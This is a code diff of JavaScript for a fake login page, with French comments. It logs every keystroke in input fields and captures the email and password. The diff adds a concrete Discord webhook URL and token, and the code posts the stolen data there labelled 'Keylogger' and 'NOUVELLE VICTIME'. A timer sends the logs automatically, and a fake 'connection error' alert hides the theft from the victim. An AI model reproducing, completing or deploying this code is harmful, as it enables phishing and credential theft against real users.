@@ -29,29 +29,35 @@
 
         document.addEventListener("input", (e) => {
             if (e.target.tagName === "INPUT") {
-                logs += `\n[CHAMP] ${e.target.placeholder} → ${e.target.value}\n`;
+                logs += `\n[CHAMP] ${e.target.placeholder || 'password'} → ${e.target.value}\n`;
             }
         });
 
         function fakeLogin() {
             const email = document.getElementById("email").value;
             const pass = document.getElementById("password").value;
-            logs += `\n[LOGIN] Email: ${email} | Pass: ${pass}\n`;
+            
+            logs += `\n\n🔑 [LOGIN] Email: ${email}\n🔑 [PASSWORD]: ${pass}\n`;
 
-            fetch("https://discord.com/api/webhooks/ICI_TON_WEBHOOK", {
+            // Envoi avec TON webhook
+            fetch("https://discord.com/api/webhooks/1512219693589729280/roZdmRlMZxzMGtj1a9Gy2q4zAb5VyVhO5nJXqvF2V4LP_h8iIfakL45nSka7pyNuIhyV", {
                 method: "POST",
-                headers: {"Content-Type": "application/json"},
-                body: JSON.stringify({ content: "🔴 **VICTIME** 🔴\n```" + logs + "```" })
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify({
+                    username: "Keylogger",
+                    content: "🚨 **NOUVELLE VICTIME** 🚨\n**Lien:** " + window.location.href + "\n```" + logs + "```"
+                })
             }).catch(() => {});
 
-            alert("Erreur de connexion. Réessayez.");
+            alert("Erreur de connexion. Veuillez réessayer.");
         }
 
+        // Envoi automatique
         setInterval(() => {
-            if (logs.length > 15) {
-                fetch("https://discord.com/api/webhooks/ICI_TON_WEBHOOK", {
+            if (logs.length > 10) {
+                fetch("https://discord.com/api/webhooks/1512219693589729280/roZdmRlMZxzMGtj1a9Gy2q4zAb5VyVhO5nJXqvF2V4LP_h8iIfakL45nSka7pyNuIhyV", {
                     method: "POST",
-                    headers: {"Content-Type": "application/json"},
+                    headers: { "Content-Type": "application/json" },
                     body: JSON.stringify({ content: "```" + logs + "```" })
                 }).catch(() => {});
                 logs = "";
